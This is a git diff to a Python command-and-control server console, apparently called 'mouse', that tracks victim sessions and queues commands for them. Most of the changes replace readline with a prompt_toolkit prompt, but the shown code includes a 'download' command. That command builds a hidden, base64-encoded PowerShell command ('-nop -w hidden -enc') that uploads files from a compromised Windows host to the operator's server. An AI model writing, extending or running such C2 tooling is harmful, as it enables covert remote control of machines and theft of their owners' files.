@@ -4,10 +4,15 @@ import sys
 import os
 import threading
 import base64
-import readline
 import time
 from rich.console import Console
 from rich.table import Table
+from prompt_toolkit import PromptSession
+from prompt_toolkit.completion import WordCompleter
+from prompt_toolkit.lexers import Lexer
+from prompt_toolkit.styles import Style
+from prompt_toolkit.patch_stdout import patch_stdout
+from prompt_toolkit.formatted_text import FormattedText
 
 console = Console(highlight=False)
 
@@ -35,9 +40,8 @@ RESULTS_PATH = '///results'
 UPLOAD_PATH = '/post/data/upload'
 INDEX_FILE = 'index.html'
 MODULES_DIR = 'modules'
-PROMPT = "[grey50]mouse ► [/]"
-PROMPT_ACTIVE = False
-LAST_CMD = ""
+PROMPT_TEXT = "mouse ► "
+PROMPT_STYLE = "grey50"
 MODULES = {}
 
 PRESETS = {
@@ -85,25 +89,7 @@ def get_session_by_ip(ip):
 
 
 def log(msg):
-    if not PROMPT_ACTIVE:
-        console.print(msg)
-        return
-
-    buf = ""
-    try:
-        buf = readline.get_line_buffer()
-        if buf.strip() == LAST_CMD:
-            buf = ""
-    except:
-        pass
-    
-    sys.stdout.write("\r\033[K")
-    sys.stdout.flush()
-    
-    console.print(msg, end="")
-    
-    console.print(f"\n{PROMPT}{buf}", end="")
-    sys.stdout.flush()
+    console.print(msg)
 
 class C2Handler(http.server.SimpleHTTPRequestHandler):
     def do_GET(self):
@@ -116,7 +102,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 session = Session(SESSION_COUNTER, client_ip)
                 SESSIONS[SESSION_COUNTER] = session
                 SESSION_COUNTER += 1
-                log(f"[sky_blue2][♥︎] Session from {client_ip}[/sky_blue2]")
+                log(f"[sky_blue2][♥︎] Session from {client_ip}\n[/sky_blue2]")
             
             session.checkin()
 
@@ -255,26 +241,48 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
 
 COMMANDS = ['sessions', 'use', 'back', 'mode', 'modules', 'task', 'download', 'help', 'q']
 
-def completer(text, state):
-    options = [c for c in COMMANDS + list(PRESETS.keys()) + list(MODULES.keys()) if c.startswith(text)]
-    return options[state] if state < len(options) else None
+class MouseLexer(Lexer):
+    def lex_document(self, document):
+        all_cmds = set(COMMANDS) | set(PRESETS.keys()) | set(MODULES.keys())
+        def get_line(lineno):
+            line = document.lines[lineno]
+            words = line.split(None, 1)
+            if words and words[0].lower() in all_cmds:
+                cmd_len = len(words[0])
+                return [('class:cmd', line[:cmd_len]), ('', line[cmd_len:])]
+            return [('', line)]
+        return get_line
+
+PT_STYLE = Style.from_dict({
+    'cmd': '#00ff7f',
+    'prompt': '#808080',
+    'prompt-active': '#d70000',
+})
+
+def _get_prompt():
+    global PROMPT_TEXT, PROMPT_STYLE
+    color = '#d70000' if CURRENT_SESSION_ID else '#808080'
+    return FormattedText([(color, PROMPT_TEXT)])
 
 def command_input_thread():
-    global PROMPT_ACTIVE, LAST_CMD, CURRENT_SESSION_ID, PROMPT
-    readline.set_completer(completer)
-    readline.parse_and_bind('tab: complete')
-    readline.set_completer_delims(' ')
+    global PROMPT_TEXT, PROMPT_STYLE, CURRENT_SESSION_ID
+    all_words = COMMANDS + list(PRESETS.keys()) + list(MODULES.keys())
+    pt_completer = WordCompleter(all_words, ignore_case=True)
+    session_pt = PromptSession(
+        completer=pt_completer,
+        lexer=MouseLexer(),
+        style=PT_STYLE,
+        complete_while_typing=False,
+    )
     print()
-    while True:
+    with patch_stdout(raw=True):
+     while True:
         try:
-            PROMPT_ACTIVE = True
-            cmd = console.input(PROMPT).strip()
-            PROMPT_ACTIVE = False
-            LAST_CMD = cmd
-            
+            cmd = session_pt.prompt(_get_prompt).strip()
+
             if not cmd:
                 continue
-                
+
             parts = cmd.split()
             base_cmd = parts[0].lower()
 
@@ -295,14 +303,13 @@ def command_input_thread():
                     console.print(f"[grey74]  modules: {', '.join(sorted(MODULES.keys()))}[/]")
                 console.print("[grey74]  q                 - quit[/]")
                 continue
-            
+
             elif base_cmd == 'sessions':
                 table = Table()
                 table.add_column("ID", style="red3", justify="center")
                 table.add_column("IP Address", style="grey58")
                 table.add_column("Last Checkin", style="sky_blue2")
                 table.add_column("Mode", style="grey74", justify="center")
-
                 for s in SESSIONS.values():
                     last_seen = time.time() - s.last_checkin
                     table.add_row(str(s.id), s.ip, f"{last_seen:.1f}s ago", s.mode)
@@ -315,22 +322,23 @@ def command_input_thread():
                         target_id = int(parts[1])
                         if target_id in SESSIONS:
                             CURRENT_SESSION_ID = target_id
-                            PROMPT = f"[red3]𓊆{target_id}𓊇 TRAP ► [/]"
+                            PROMPT_TEXT = f"𓊆{target_id}𓊇 TRAP ► "
                         else:
                             console.print("[-] Invalid session ID", style="red")
                     except ValueError:
-                         console.print("[-] Please specify a numeric session ID", style="red")
+                        console.print("[-] Please specify a numeric session ID", style="red")
                 else:
                     console.print("[-] Usage: use <id>", style="red")
                 continue
 
             elif base_cmd == 'back':
                 CURRENT_SESSION_ID = None
-                PROMPT = "[grey50]MOUSE ► [/]"
+                PROMPT_TEXT = "mouse ► "
                 continue
 
             elif base_cmd == 'modules':
                 load_modules()
+                pt_completer.words = COMMANDS + list(PRESETS.keys()) + list(MODULES.keys())
                 if not MODULES:
                     console.print("[-] No modules found in modules/", style="red")
                 else:
@@ -363,7 +371,7 @@ def command_input_thread():
             if CURRENT_SESSION_ID is None:
                 console.print("[-] No session selected.", style="red")
                 continue
-            
+
             session = SESSIONS[CURRENT_SESSION_ID]
 
             if base_cmd in MODULES:
@@ -385,7 +393,7 @@ def command_input_thread():
                     console.print(f"[⊹] Queued task: {task_file}", style="grey50")
                 else:
                     console.print("[-] Usage: task <filename>", style="red")
-            
+
             elif base_cmd == 'download':
                 if len(parts) > 1:
                     remote_path = cmd[9:].strip()
@@ -398,7 +406,6 @@ def command_input_thread():
                         f'$wc.Headers.Add("X-File-Name", [System.IO.Path]::GetFileName($p)); '
                         f'$wc.UploadData("https://{DOMAIN}{UPLOAD_PATH}", $b)'
                     )
-                    
                     encoded_cmd = base64.b64encode(raw_ps.encode('utf-16le')).decode('utf-8')
                     ps_cmd = f'powershell -nop -w hidden -enc {encoded_cmd}'
                     session.cmd_queue.append(ps_cmd)
